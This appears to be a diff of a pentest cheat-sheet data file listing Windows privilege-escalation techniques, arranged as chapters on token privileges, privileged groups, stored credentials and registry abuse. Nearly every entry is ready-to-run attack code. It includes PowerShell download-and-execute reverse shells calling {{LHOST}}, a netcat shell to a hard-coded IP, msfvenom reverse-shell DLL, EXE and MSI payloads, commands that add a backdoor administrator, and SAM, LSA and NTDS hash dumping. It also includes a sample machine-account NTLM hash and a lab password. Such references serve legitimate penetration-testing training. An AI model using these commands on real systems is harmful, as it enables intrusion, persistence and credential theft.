-### --- AFTER running the command, search in the file for the term 'WRITABLE!' --- ###
-$out=".\\TaskAudit_$(Get-Date -Format 'yyyyMMdd_HHmmss').txt"; $now=Get-Date; $cu=[System.Security.Principal.WindowsIdentity]::GetCurrent(); $cp=New-Object System.Security.Principal.WindowsPrincipal($cu); Get-ScheduledTask | Where-Object {$_.State -ne 'Disabled'} | ForEach-Object { $info=$_ | Get-ScheduledTaskInfo; $bin=$_.Actions.Execute; $fe=$bin -and (Test-Path $bin -ErrorAction SilentlyContinue); $acl=if($fe){Get-Acl $bin}else{$null}; $perms=if($acl){$acl.Access | ForEach-Object {"      - $($_.IdentityReference): $($_.FileSystemRights)"} | Out-String}else{'N/A'}; $sig=if($fe){(Get-AuthenticodeSignature $bin).SignerCertificate.Subject}else{'N/A'}; $hash=if($fe){(Get-FileHash $bin -Algorithm SHA256).Hash}else{'N/A'}; $wr=if($acl){($acl.Access | Where-Object {$_.FileSystemRights -match 'Write|FullControl|Modify' -and ($_.IdentityReference -eq $cu.Name -or $cp.IsInRole($_.IdentityReference))} | Measure-Object).Count -gt 0}else{$false}; $rd=if($info.LastRunTime){$now-$info.LastRunTime}else{$null}; $ds=if($rd){"$([math]::Floor($rd.TotalHours))h $($rd.Minutes)m $($rd.Seconds)s"}else{'N/A'}; $nr=if($info.NextRunTime){$info.NextRunTime-$now}else{$null}; $ns=if($nr -and $nr.TotalSeconds -gt 0){"in $([math]::Floor($nr.TotalDays))d $($nr.Hours)h $($nr.Minutes)m $($nr.Seconds)s"}elseif($nr){"OVERDUE by $([math]::Floor([math]::Abs($nr.TotalHours)))h $([math]::Abs($nr.Minutes))m $([math]::Abs($nr.Seconds))s"}else{'N/A'}; $desc=if($_.Description){if($_.Description.Length -gt 60){$_.Description.Substring(0,60)+'...'}else{$_.Description}}else{'(none)'}; $wt=if($wr){"[WRITABLE!]"}else{""}; $ws=if($wr){"YES - POTENTIAL PRIVESC!"}else{"No"}; "\`n  +==================================================================================+\`n  |  TASK: $($_.TaskName) $wt\`n  +==================================================================================+\`n\`n    [ GENERAL INFO ]\`n      Path:            $($_.TaskPath)\`n      State:           $($_.State)\`n      Author:          $(if($_.Author){$_.Author}else{'(none)'})\`n      Description:     $desc\`n\`n    [ EXECUTION ]\`n      Binary:          $(if($bin){$bin}else{'(none)'})\`n      Arguments:       $(if($_.Actions.Arguments){$_.Actions.Arguments}else{'(none)'})\`n      Working Dir:     $(if($_.Actions.WorkingDirectory){$_.Actions.WorkingDirectory}else{'(none)'})\`n      Run As:          $(if($_.Principal.UserId){$_.Principal.UserId}else{'(none)'})\`n      Run Level:       $($_.Principal.RunLevel)\`n\`n    [ TIMING ]\`n      Current Time:    $($now.ToString('yyyy-MM-dd HH:mm:ss'))\`n      Last Run:        $($info.LastRunTime)\`n      Running For:     $ds\`n      Next Run:        $(if($info.NextRunTime){$info.NextRunTime}else{'(not scheduled)'})\`n      Next Run In:     $ns\`n      Last Result:     $($info.LastTaskResult)\`n      Missed Runs:     $($info.NumberOfMissedRuns)\`n\`n    [ FILE SECURITY ]\`n      Owner:           $(if($acl){$acl.Owner}else{'N/A'})\`n      SHA256:          $hash\`n      Signature:       $(if($sig){$sig}else{'N/A'})\`n      Writable:        $ws\`n      Permissions:\`n$perms\`n  +----------------------------------------------------------------------------------+" } | Out-File -FilePath $out -Encoding UTF8; Write-Host "Saved: $out"
-`,
-                code_language: bash,
-            },
-
-        ]
-    },
-    {
-        chapter: "4. Escalation path: WSL, Local exploits & automated tooling",
-        checks: [
-            {
-                title: "winPEAS.exe",
-                description: "winPEAS.exe script for local enumeration",
-                code: `# https://github.com/peass-ng/PEASS-ng/tree/master/winPEAS
-
-# https://github.com/peass-ng/PEASS-ng/blob/master/winPEAS/winPEASps1/winPEAS.ps1                                        
-# winPEAS using a powershell script
-powershell -ep bypass -c ".\\winPEAS.ps1"
-
-# https://github.com/peass-ng/PEASS-ng/releases/latest/download/winPEASany_ofs.exe
-# winPEAS using a .exe file
-.\\winPEASany_ofs.exe -h`,
-                code_language: powershell,
-            },
-            {
-                title: "PowerUp.ps1",
-                description: "PowerUp.ps1 script for local enumeration",
-                code: `# https://github.com/PowerShellMafia/PowerSploit/tree/master/Privesc
-                    
-# bypass execution policy
-powershell -ep bypass
-
-# Load the 'Powerup' script into memory
-. .\\Powerup.ps1
-
-# execute checks (see git url for specific checks)
-Invoke-AllChecks
-`,
-                code_language: powershell,
-            },
-            {
-                title: "Windows-exploit-suggester.py",
-                description: "Windows-exploit-suggester.py script for local enumeration",
-                code: `# https://github.com/AonCyberLabs/Windows-Exploit-Suggester (python2)
-# https://github.com/Pwnistry/Windows-Exploit-Suggester-python3.git (python3)
-./windows-exploit-suggester.py --update
-./windows-exploit-suggester.py --database GENERATED_FILE.xlsx --systeminfo OUTPUT_WINDOWS_SYSTEMINFO.txt`,
-                code_language: powershell,
-            },
-            {
-                title: "Metasploit local exploit suggester",
-                description: "Metasploit local exploit suggester step-by-step for local enumeration",
-                code: `##### all commands are within metasploit #####
-# After gaining a meterpreter session, background it: ctrl + z
-# gather all active sessions
-sessions
-
-# use local exploit suggester & set session to session X
-use post/multi/recon/local_exploit_suggester
-set SESSION X
-
-# RUN the exploit suggester
-run`,
-                code_language: powershell,
-            },
-            {
-                title: "Metasploit kernel exploitation",
-                description: "Use metasploit for kernel exploitation",
-                code: `##### all commands are within metasploit #####
-# After gaining a meterpreter session, background it: ctrl + z
-# gather all active sessions
-sessions
-
-# use local exploit suggester & set session to session X
-use post/multi/recon/local_exploit_suggester
-set SESSION X
-
-# RUN the exploit suggester
-run
-
-# check which exploits could potentially work and use a specific one, e.g. 
-use exploit/windows/local/ms10_015_kitrap0d
-
-# set the options
-set session X
-
-# run the exploit against the target
-run`,
-                code_language: bash,
-            },
-            {
-                title: "Manual kernel exploitation",
-                description: "Exploit kernels manually",
-                code: ` # run windows exploit suggester
-./windows-exploit-suggester.py --update
-./windows-exploit-suggester.py --database GENERATED_FILE.xlsx --systeminfo OUTPUT_WINDOWS_SYSTEMINFO.txt
-
-# retrieve pre-compiled exploits from
-git clone https://github.com/SecWiki/windows-kernel-exploits
-
-# run the exploit, as explained in the kernel-exploit directory
-# https://github.com/SecWiki/windows-kernel-exploits/tree/master/MS10-059`,
-                code_language: bash,
-            },
-            {
-                title: "Windows subsystem for Linux",
-                description: "Check if you are in a environment that has WSL installed",
-                code: `# navigate to the mountpoint of the wsl filesystem
-cd C:\\Users\\$($env:USERNAME)\\AppData\\Local\\Packages\\CanonicalGroupLimited.UbuntuonWindows_79rhkp1fndgsc\\LocalState\\rootfs\\
-
-# locate 'bash.exe' from C:\\ directory
-dir /s bash.exe
-
-# locate 'wsl.exe' from C:\\ directory
-dir /s wsl.exe
-
-# execute wsl.exe or bash.exe
-wsl whoami
-./ubuntun1604.exe config --default-user root
-wsl whoami
-wsl python -c 'BIND_OR_REVERSE_SHELL_PYTHON_CODE'
-`,
-                code_language: bash,
-            }
-        ]
-    },
-    {
-        chapter: "5. Escalation path: Token attacks & low-priv service accounts",
-        // https://github.com/gtworek/Priv2Admino
-        checks: [
-            {
-                title: "SeImpersonatePrivilege",
-                description: "Check if the tokens you currently have, can be used to escalate privileges",
-                code: `# 1. check your group & user tokens
-whoami /priv
-
-# 2. compare (enabled and disabled) tokens to the following github URL.
-# https://github.com/gtworek/Priv2Admin
-
-##### 1. SeImpersonatePrivilege
-##### OPTION 1: GodPotato - affected versions: Windows Server 2012 - Windows Server 2022 / Windows 8 - Windows 11
-# reference: https://github.com/BeichenDream/GodPotato
-
-# 1. download the appropriate GodPotato version from: https://github.com/BeichenDream/GodPotato/releases/tag/V1.20
-...
-
-# 2. execute GodPotato with the command you want to run as SYSTEM
-.\\GodPotato-NET4.exe -cmd "cmd /c whoami"
-
-# 3. add a user to the local administrators group & disable remote UAC restrictions
-.\\GodPotato-NET4.exe -cmd "cmd /c net user tempUserG DiffPword951 /add";
-.\\GodPotato-NET4.exe -cmd "cmd /c net localgroup Administrators tempUserG /add";
-.\\GodPotato-NET4.exe -cmd "cmd /c reg add HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f";
-
-##### OPTION 2: Printspoofer - affected versions: Windows 10 and Server 2016/2019.
-# 1. download the printSpoofer exploit (64 or 32 bit)
-wget https://github.com/itm4n/PrintSpoofer/releases/download/v1.0/PrintSpoofer64.exe
-
-# 2. execute printspoofer with the command you want to run as SYSTEM
-PrintSpoofer64.exe -i -c powershell.exe
-PrintSpoofer64.exe -c "c:\\Temp\\nc.exe 10.10.13.37 1337 -e cmd"
-
-##### OPTION 3: (before windows server 2019) JuicyPotato / SweetPotato
-# reference : https://jlajara.gitlab.io/Potatoes_Windows_Privesc
-
-# Search for correct potato exploitation. In this example: JuicyPotato.exe (Sweet potato will probably work aswell)
-
-# 1. download JuicyPotato.exe : https://github.com/ohpe/juicy-potato
-wget https://github.com/ohpe/juicy-potato/releases/download/v0.1/JuicyPotato.exe
-
-# 2. execute JuicyPotato with the command you want to run as SYSTEM
-# reference for correct clsid: https://ohpe.it/juicy-potato/CLSID/
-.\\JuicyPotato.exe -l 1337 -c "{4991d34b-80a1-4291-83b6-3328366b9097}" -p "c:\\windows\\system32\\cmd.exe" -a "/c powershell IEX(New-Object Net.WebClient).DownloadString('http://{{LHOST}}:80/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress {{LHOST}} -Port {{LPORT}}" -t *`,
-                code_language: powershell,
-            },
-            {
-                title: "SeBackupPrivilege",
-                description: "Check if the tokens you currently have, can be used to escalate privileges",
-                code: `# 1. check your group & user tokens
-whoami /priv
-
-# 2. compare (enabled and disabled) tokens to the following github URL.
-# https://github.com/gtworek/Priv2Admin
-
-##### 2. SeBackupPrivilege
-# reference : https://github.com/nickvourd/Windows-Local-Privilege-Escalation-Cookbook/blob/master/Notes/SeBackupPrivilege.md
-# reference for dumping AD hashes : https://medium.com/r3d-buck3t/windows-privesc-with-sebackupprivilege-65d2cd1eb960
-
-##### OPTION 1: DUMP SAM hashes
-# 1. Create a temp directory
-mkdir C:\\temp
-
-# 2. Copy the sam and system hive of HKLM to C:\\windows\\temp and then download them 
-# NOTE : The hives are different then the plaintext SAM/SYSTEM file
-
-reg save hklm\\sam C:\\windows\\temp\\sam.hive
-reg save hklm\\system C:\\windows\\temp\\system.hive
-
-# 3.
-# Download to attacking machine..
-
-# 4. Dump the NTLM hashes from the SAM && SYSTEM hive file
-secretsdump.py -sam sam.hive -system system.hive LOCAL
-
-##### OPTION 2: copy the entire 'administrators' directory to a temp directory, and then download it
-# reference: https://github.com/k4sth4/SeBackupPrivilege
-robocopy /b C:\\users\\administrator\\desktop C:\\Windows\\temp\\test
-
-##### OPTION 3: DUMP SAM and LSA secrets (machine accounts)
-# 1. save the SECURITY and SAM hives from HKLM to C:\\windows\\temp
-reg save hklm\\sam C:\\windows\\temp\\sam.hive
-reg save hklm\\security C:\\windows\\temp\\security.hive
-
-# 2. download the SAM and SECURITY hives to your attacking machine and dump the hashes
-secretsdump.py -security security.hive -system system.hive LOCAL
-
-##### OPTION 4: DUMP AD user hashes (domain accounts) - see the reference
-# 1. create a script named 'script.txt' that can be used by 'diskshadow' (attacker machine)
-"""
-set verbose on
-set metadata C:\\Windows\\Temp\\meta.cab
-set context clientaccessible
-set context persistent
-begin backup
-add volume C: alias cdrive
-create
-expose %cdrive% E:
-end backup
-"""
-
-# 2. use unix2dos to convert it to dos format (attacker machine), then upload it to the target machine
-unix2dos script.txt
-
-# 3. run diskshadow with the script you just created (target machine)
-diskshadow /s script.txt
-
-# 4. copy the ntds.dit and SYSTEM file to a temp directory (target machine)
-robocopy /b E:\\Windows\\ntds . ntds.dit
-robocopy /b E:\\Windows\\System32\\config system SYSTEM
-
-# 5. download the ntds.dit and SYSTEM file to your attacking machine
-...
-
-# step 6. dump the AD user hashes from the ntds.dit && SYSTEM hive file (attacker machine)
-secretsdump.py -ntds ntds.dit -system SYSTEM LOCAL`,
-                code_language: powershell
-            },
-            {
-                title: "SeRestorePrivilege",
-                description: "Escalate privileges with 'SeRestorePrivilege'",
-                code: `# 1. check your group & user tokens
-whoami /priv
-
-# 2. compare (enabled and disabled) tokens to the following github URL.
-# https://github.com/gtworek/Priv2Admin
-
-##### 2. SeRestorePrivilege
-# reference   : (original) https://github.com/xct/SeRestoreAbuse
-# useful fork : https://github.com/N1et/SeRestoreAbuseWithRevShell
-# hacktricks  : https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/privilege-escalation-abusing-tokens.html
-
-# TIP:
-# SeRestorePrivilege allows a user to write to any file, regardless of the ACL on the file (ONLY works with 'move', not with 'copy')
-
-##### OPTION 1: Utilizing 'SeRestoreAbuse.exe'
-# 1. Download the pre-compiled .exe from https://github.com/N1et/SeRestoreAbuseWithRevShell/tree/main/x64/Release
-....
-
-# 2. Upload the .exe file to target machine and setup a listener on the attacker machine
-rlwrap nc -lvnp {{LPORT}}
-
-# 3. Execute the payload on the target machine
-.\\SeRestoreAbuse.exe -revshell {{LHOST}}:{{LPORT}}
-
-##### OPTION 2: Utilizing 'utilman.exe' and 'cmd.exe' (requires RDP session)
-# 1. Rename 'utilman.exe' to 'utilman.old' & rename 'cmd.exe' to 'utilman.exe' (victim machine)
-move C:\\Windows\\System32\\utilman.exe C:\\Windows\\System32\\utilman.old
-move C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\utilman.exe
-
-# 2. Login from your attacker machine using RDP on the victim machine
-rdesktop {{RHOST}}
-
-# 3. When at the login screen, press 'Windows key + U' to open a command prompt with SYSTEM privileges
-...
-`,
-                code_language: powershell
-            },
-            {
-                title: "SeManageVolumePrivilege",
-                description: "Abuse the SeManageVolumePrivilege to escalate privileges",
-                code: `# 1. check your group & user tokens
-whoami /priv
-
-# 2. compare (enabled and disabled) tokens to the following github URL.
-# https://github.com/gtworek/Priv2Admin
-
-##### SeManageVolumePrivilege:
-# https://medium.com/@0xrave/nagoya-proving-grounds-practice-walkthrough-active-directory-bef41999b46f
-# https://systemweakness.com/proving-grounds-practise-active-directory-box-access-79b1fe662f4d
-
-##### START EXPLOITATION
-# 1. Retrieve the following exploit
-wget https://github.com/CsEnox/SeManageVolumeExploit/releases/download/public/SeManageVolumeExploit.exe
-
-# 2. execute the exploit on the target host where you have the SeManageVolumePrivilege enabled
-SeManageVolumeExploit.exe
-
-# 3. generate a malicious .dll file and upload it to the target host
-msfvenom -a x64 -p windows/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f dll -o tzres.dll
-
-# 4. upload tzres.dll to the target host, and copy it in the 'wbem' directory
-copy tzres.dll C:\\Windows\\System32\\wbem\\tzres.dll
-
-# 5. create a listener
-create a listener (e.g. : rlwrap nc -lvnp {{LPORT}})
-
-# 6. execute the exploit by invoking 'systeminfo'
-systeminfo
-
-##### ALTERNATIVE METHODS TO EXECUTE THE EXPLOIT #####
-# https://github.com/Daniel-Ayz/OSCP
-
-# 1. repeat step 1 to 3 from above, but name the file 'Printconfig.dll' instead of 'tzres.dll'
-
-# 2. upload Printconfig.dll to the target host, and copy it to the target directory
-copy Printconfig.dll C:\\Windows\\System32\\spool\\drivers\\x64\\3\\
-
-# press Yes
-# 3. setup a listener
-rlwrap nc -lvnp {{LPORT}}
-
-# 4. on the target - run the trigger to execute the exploit
-powershell
-$type = [Type]::GetTypeFromCLSID("{854A20FB-2D44-457D-992F-EF13785D2B51}")
-$object = [Activator]::CreateInstance($type)
-
-# 5. You should now have a shell as NT AUTHORITY\\SYSTEM
-
-##### Alternative: using the WER method: https://github.com/sailay1996/WerTrigger/tree/master
-
-##### END EXPLOITATION`,
-                code_language: powershell
-            },
-            {
-                title: "SeLoadDriverPrivilege (TODO)",
-                description: "Abuse the SeLoadDriverPrivilege to escalate privileges",
-                code: `##### REQUIREMENTS:
-<...>
-
-TODO!
-##### REFERENCE:
-# https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/privileged-accounts-and-token-privileges#seloaddriverprivilege
-# https://github.com/JoshMorrison99/SeLoadDriverPrivilege
-
-##### START EXPLOITATION
-<...>
-
-##### END EXPLOITATION`,
-                code_language: powershell
-            },
-            {
-                title: "low-privileged service account",
-                description: "Upgrade the privileges of a low-privileged service account",
-                code: `##### REQUIREMENTS:
-# You have access to a low-privileged service account
-
-##### EXPLANATION:
-# It is possible to upgrade the privileges of a low-privileged service account to a higher privileged account by utilizing 'FullPowers.exe' 
-    
-##### REFERENCE:
-- https://github.com/itm4n/FullPowers
-
-##### START EXPLOITATION
-
-# 1. view newly gained privileges
-./FullPowers.exe -c 'whoami /priv'
-
-# 2. execute a reverse shell as a user with more privileges
-./FullPowers.exe -c 'powershell IEX(New-Object Net.WebClient).DownloadString('http://{{LHOST}}:80/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress {{LHOST}} -Port {{LPORT}}'
-
-##### END EXPLOITATION`,
-                code_language: bash,
-            },
-        ]
-    },
-    {
-        chapter: "6. Escalation path: Privileged groups",
-        checks: [
-            {
-                title: "Server Operators",
-                description: "Abuse the Server Operators group to escalate privileges",
-                code: `##### REQUIREMENTS:
-# you are part of the 'Server Operators' group
-
-##### EXPLANATION:
-# This membership allows users to configure Domain Controllers with the following privileges: (https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/privileged-accounts-and-token-privileges#server-operators)
-
-# Allow log on locally
-# Back up files and directories
-# Change the system time
-# Change the time zone
-# Force shutdown from a remote system
-# Restore files and directories
-# Shut down the system
-    
-##### REFERENCE:
-- https://www.hackingarticles.in/windows-privilege-escalation-server-operator-group/
-- https://adminions.ca/books/windows-attacks-and-enumerations/page/windows-local-privilege-escalation
-
-##### START EXPLOITATION
-# 1: setup a listener (Attacker machine)
-rlwrap nc -lvnp {{LPORT}}
-
-# 2. generate a reverse shell, then upload a shell to the target machine (.exe)
-msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f exe > reverse.exe
-upload reverse.exe
-
-# 3. Update the 'binpath' of the service 'vss' to the path of the shell you just uploaded (target machine)
-sc.exe config vss binPath="C:\\Path\\reverse.exe"
-
-# 4. Stop the service 'vss' (target machine)
-sc.exe stop vss
-
-# 5. Start the service 'vss' to execute the shell with SYSTEM privileges (target machine)
-sc.exe start vss
-
-##### END EXPLOITATION`,
-                code_language: bash,
-            },
-            {
-                title: "Backup Operators (remote)",
-                description: "Abuse the Backup Operators group to escalate privileges",
-                code: `##### REQUIREMENTS:
-# you are part of the 'Backup Operators' group (only tested within an AD environment)
-
-##### EXPLANATION:
-# this membership allows users to remotely interact with a service, dump the SAM, SYSTEM and SECURITY file, and possibly extract the ntds.dit file
-    
-##### REFERENCE:
-# - https://www.thehacker.recipes/ad/movement/credentials/dumping/sam-and-lsa-secrets
-
-##### START EXPLOITATION
-
-# 1. dump the SAM, SYTEM and SECURITY registry of a windows host, and save it to the sysvol share
-reg.py '{{DOMAIN}}'.'{{ROOTDNS}}'/'{{USERNAME}}':'{{PASSWORD}}'@{{RHOST}} save -keyName 'HKLM\\SAM' -o '\\\\{{RHOST}}\\SYSVOL\\'
-reg.py '{{DOMAIN}}'.'{{ROOTDNS}}'/'{{USERNAME}}':'{{PASSWORD}}'@{{RHOST}} save -keyName 'HKLM\\SYSTEM' -o '\\\\{{RHOST}}\\SYSVOL\\'
-reg.py '{{DOMAIN}}'.'{{ROOTDNS}}'/'{{USERNAME}}':'{{PASSWORD}}'@{{RHOST}} save -keyName 'HKLM\\SECURITY' -o '\\\\{{RHOST}}\\SYSVOL\\'
-
-# 2. download the SAM, SYSTEM and SECURITY registry hives to your attacking machine
-...
-
-# 3. dump the hashes using secretsdump.py
-secretsdump.py -sam SAM -system SYSTEM -security SECURITY LOCAL
-
-# 4. remotely dump the ntds.dit file, utilizing the machine account (or administrator account)
-secretsdump.py -hashes '{{HASH}}' '{{DOMAIN}}'.'{{ROOTDNS}}'/'{{USERNAME}}'\@{{RHOST}}
-
-###
-# --- alternative using the machine account --- #
-###
-secretsdump.py -hashes 'aad3b435b51404eeaad3b435b51404ee:0553a08c0df714d3fa0d681e25640909' 'medtech'.'com'/'DC01\$'@192.168.42.10
-
-##### END EXPLOITATION`,
-                code_language: bash,
-            },
-            {
-                title: "UAC Elevation via RDP",
-                description: "Elevate to full token privileges via 'Run as administrator'",
-                code: `##### REQUIREMENTS:
-# You are part of a privileged group (e.g., Backup Operators, Server Operators, DnsAdmins)
-# You have RDP access to the target machine
-
-##### EXPLANATION:
-# When users in privileged groups log in, UAC creates two tokens:
-# - Filtered token (default): Dangerous privileges are stripped
-# - Full token (locked): All group privileges are present
-#
-# "Run as administrator" with your OWN credentials unlocks the full token.
-# This reveals privileges like SeBackupPrivilege, SeRestorePrivilege, etc.
-
-##### REFERENCE:
-- https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/privileged-groups-and-token-privileges
-
-##### START EXPLOITATION
-# 1. RDP into the target machine
-xfreerdp3 /v:'{{RHOST}}' /u:'{{USERNAME}}' /p:'{{PASSWORD}}'
-
-# 2. Open CMD/PowerShell as administrator (enter YOUR OWN credentials at UAC prompt)
-# Right-click CMD/PowerShell > "Run as administrator" > Enter {{USERNAME}} & {{PASSWORD}}
-
-# 3. Verify your elevated privileges (target machine)
-whoami /priv
-
-# 4. Continue exploitation based on available privileges:
-# - SeBackupPrivilege    → Dump SAM/SYSTEM, extract hashes
-# - SeRestorePrivilege   → Overwrite system files, DLL hijacking
-# - SeLoadDriverPrivilege → Load malicious drivers
-
-##### END EXPLOITATION`,
-                code_language: bash,
-            },
-        ]
-    },
-    {
-        chapter: "7. Escalation path: Stored credentials / AD-objects",
-        checks: [
-            {
-                title: "cmdkey /list & runas.exe",
-                description: "Using the credentials obtained from cmdkey /list, execute commands under that users identity.",
-                code: `# 1. Check if there are any credentials saved
-cmdkey /list
-
-# 2A. If so, impersonate and execute commands under that user
-# '/savecred' tells to impersonate the user 'ACCESS\\Administrator'
-C:\\Windows\\System32\\runas.exe /savecred /user:ACCESS\\Administrator "C:\\Windows\\System32\\cmd.exe /c powershell IEX(New-Object Net.WebClient).DownloadString('http://{{LHOST}}:80/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress {{LHOST}} -Port {{LPORT}}"
-
-# 2B alternative: utilize sharpdpapi.exe
-.\\sharpdpapi credentials /password:"{{PASSWORD}}"`,
-                code_language: powershell,
-            },
-            {
-                title: "Check for saved credentials",
-                description: "Check for valid credentials in the 'Credentials' directory of the current user",
-                code_language: "language-powershell",
-                code: `##### REQUIREMENTS:
-# A. SID of the user
-# B. Password of the user
-# C. Masterkey file (from AppData\Roaming\Microsoft\Protect\<USER_SID>\<MASTERKEY_GUID>)
-# D. Credential file (from AppData\Roaming\Microsoft\Credentials\<CRED_FILE>)
-
-##### OPTION 1: extract creds using dpapi.py to extract credentials from DPAPI files
-# reference: 
-https://0xdf.gitlab.io/2025/11/01/htb-voleur.html#
-
-# 1. retrieve the masterkey (save it for command 2)
-dpapi.py masterkey -file <MASTER_KEY_FILE> -sid <USER_SID> -password <USER_PASSWORD>
-
-# 2. retrieve the credentials
-dpapi.py credential -file <CRED_FILE> -key <MASTERKEY_PASSWORD_HEX>
-
-##### Example: (voleur.htb) - home directory of user 'todd.wolfe'
-# 1. retrieve the masterkey (save it for command 2)
-dpapi.py masterkey -file AppData/Roaming/Microsoft/Protect/S-1-5-21-3927696377-1337352550-2781715495-1110/08949382-134f-4c63-b93c-ce52efc0aa88 -sid S-1-5-21-3927696377-1337352550-2781715495-1110 -password NightT1meP1dg3on14
-
-# 2. retrieve the credentials
-dpapi.py credential -file AppData/Roaming/Microsoft/Credentials/772275FAD58525253490A9B0039791D3 -key 0xd2832547d1d5e0a01ef271ede2d299248d1cb0320061fd5355fea2907f9cf879d10c9f329c77c4fd0b9bf83a9e240ce2b8a9dfb92a0d15969ccae6f550650a83
-`
-            },
-            {
-                title: "Check the recyclebin",
-                description: "Check the recyclebin for stored credentials / AD-objects",
-                code_language: "language-powershell",
-                code: `# 1. Check the recyclebin for stored credentials / AD-objects
-Get-ADObject -filter 'isDeleted -eq $true' -includeDeletedObjects -Properties *
-
-# list a specific deleted object (e.g. 'todd.wolfe' from voleur.htb)
-Get-ADObject -Filter "samaccountname -like 'todd.wolfe'" -IncludeDeletedObjects
-                
-# 2. If any useful objects are found, restore them
-Get-ADObject -Filter "samaccountname -like 'todd.wolfe'" -IncludeDeletedObjects | Restore-ADObject          `
-            },
-        ]
-    },
-    {
-        chapter: "8. Escalation path: Registry",
-        checks: [
-            {
-                title: "Autorun - Modifable registry autoruns",
-                description: "Check for modifable registry autoruns and configs",
-                code: `# Check for modifable registry autoruns and configs
-# autoruns are tasks that normally start when a user logs in or drives get attached
-
-# 1. Download PowerUp.ps1 and load it into memory
-powershell -ep bypass
-. .\\PowerUp.ps1
-
-# 2. Invoke-AllChecks
-Invoke-AllChecks
-
-# 3. if the section 'Checking for modifable registry autoruns and configs...' has a program specified (after running PowerUp.ps1), check the permissions on the specified file and replace it by the file that you want to execute (e.g. reverse shell)`,
-                code_language: powershell,
-            },
-            {
-                title: "Search for passwords in the registry",
-                description: "Search for passwords in the registry",
-                code: `# Retrieves the encrypted VNC password stored in the registry
-reg query "HKCU\\Software\\ORL\\WinVNC3\\Password"
-
-# Checks registry keys for auto-login credentials on Windows
-reg query "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\Currentversion\\Winlogon"
-
-# Fetches SNMP service configuration details
-reg query "HKLM\\SYSTEM\\Current\\ControlSet\\Services\\SNMP"
-
-# Lists saved sessions and configuration for PuTTY
-reg query "HKCU\\Software\\SimonTatham\\PuTTY\\Sessions"
-
-# Searches for any registry entries labeled 'password' with a string type in HKLM
-reg query HKLM /f password /t REG_SZ /s
-
-# Searches for any registry entries labeled 'password' with a string type in HKCU
-reg query HKCU /f password /t REG_SZ /s`,
-                code_language: powershell,
-            },
-            {
-                title: "Abusing 'AlwaysInstallElevated' privilege",
-                description: "Abuse the 'AlwaysInstallElevated' option, which installs .msi files as an privileged user",
-                code: `##### OPTION 1: manual confirmation
-##### IMPORTANT: executing the .msi file may result in buggy executions of '.msi' files (Shenzi - Offsec proving grounds). Make sure you execute a .msi file once and correctly
-
-# 1. execute the following registry queries             
-reg query HKLM\\Software\\Policies\\Microsoft\\Windows\\Installer
-reg query HKCU\\Software\\Policies\\Microsoft\\Windows\\Installer
-
-# 2. look for the returned value. If this is '0x1' (1) for both queries, you have elevated privileges and you can install .msi files as an privileged user
-
-# 3. 
-# OPTION 1: generate a reverse shell with msfvenom
-msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f msi -o rev-{{LPORT}}.msi
-
-# OPTION 2: create a user 'rottenadmin' and add the user to the admin group
-msfvenom -p windows/adduser USER=rottenadmin PASS=P@ssword123! -f msi -o alwe.msi
-
-# 4. Upload the .msi file to the target machine and execute it # MAKE 100% SURE YOUR PAYLOAD IS CORRECT
-# OPTION 1: execute it directly (verified) 
-.\\rev-{{LPORT}}.msi # (worked on shenzi - offsec)
-.\\alwe.msi
-
-# OPTION 2: Utilize msiexec to execute the payload
-msiexec /quiet /qn /i rev-{{LPORT}}.msi
-msiexec /quiet /qn /i alwe.msi
-
-# msiexec options are
-# /quiet : quiet mode, this means suppress any messages to the user while installing
-# /qn : specifies no GUI
-# /i : specifies normal installation
-
-##### OPTION 2: Abusing the 'alwaysInstallElevated' registry, installs .msi files as an privileged user, which could result in a privileged shell
-## option 1: execute PowerUp.ps1
-# 1. execute Invoke-AllChecks
-Invoke-AllChecks
-
-# 2. Look for the section 'Checking for modifidable registry autoruns and configs...', if there are results here, chances are big you can create an .msi reverse shell (msfvenom)`,
-                code_language: powershell,
-            },
-            {
-                title: "privesc through 'regsvc' registry key",
-                description: "escalate privileges through 'regsvc' registry key",
-                code: `# 1. Check the permissions on the 'regsvc' registry key:
+                title: "Escalation via weak service registry key (regsvc)",
+                description: "FullControl on a service registry key: set ImagePath to your executable.",
+                code: `# 1. Show the ACL of the 'regsvc' service registry key
 Get-Acl -Path hklm:\\System\\CurrentControlSet\\services\\regsvc | Format-List
 
-# 2. Review the output. If any low-privileged user groups you are part of have FullControl (e.g., NT AUTHORITY\\INTERACTIVE),
-#    proceed with creating or modifying the registry service entry.
+# 2. Continue if one of your groups has FullControl (e.g. INTERACTIVE)
 
-# 3. Create or update the 'regsvc' registry service with a specified windows service executable (compile the 'windows_service.c' with the .sh file (add shell commands in the windows_service.c file beforehand) - https://github.com/michel-this-mountain/pentest-resources/tree/main/general/privesc/windows/registry_service)
-#    copy the executable to the victim machine (x.exe) and add it as the 'regsvc' service
+# 3. Upload your service exe (x.exe) and set it as the ImagePath of 'regsvc'
+# Note: build x.exe from windows_service.c (add your commands) with the .sh:
+# https://github.com/michel-this-mountain/pentest-resources/tree/main/general/privesc/windows/registry_service
 reg add HKLM\\SYSTEM\\CurrentControlSet\\services\\regsvc /v ImagePath /t REG_EXPAND_SZ /d c:\\temp\\x.exe /f
 
-# 4. start the service (in 'https://tryhackme.com/r/room/windowsprivescarena' only worked from cmd.exe)
+# 4. Start the service from cmd.exe ('sc' is Set-Content in PowerShell)
+# Note: tested on https://tryhackme.com/r/room/windowsprivescarena
 sc start regsvc
 
-# 5. reset the 'regsvc' registry key
+# 5. Clean up: reset the ImagePath of the 'regsvc' key
 reg add HKLM\\SYSTEM\\CurrentControlSet\\Services\\regsvc /v ImagePath /t REG_EXPAND_SZ /d "" /f`,
                 code_language: powershell,
             },
         ]
     },
     {
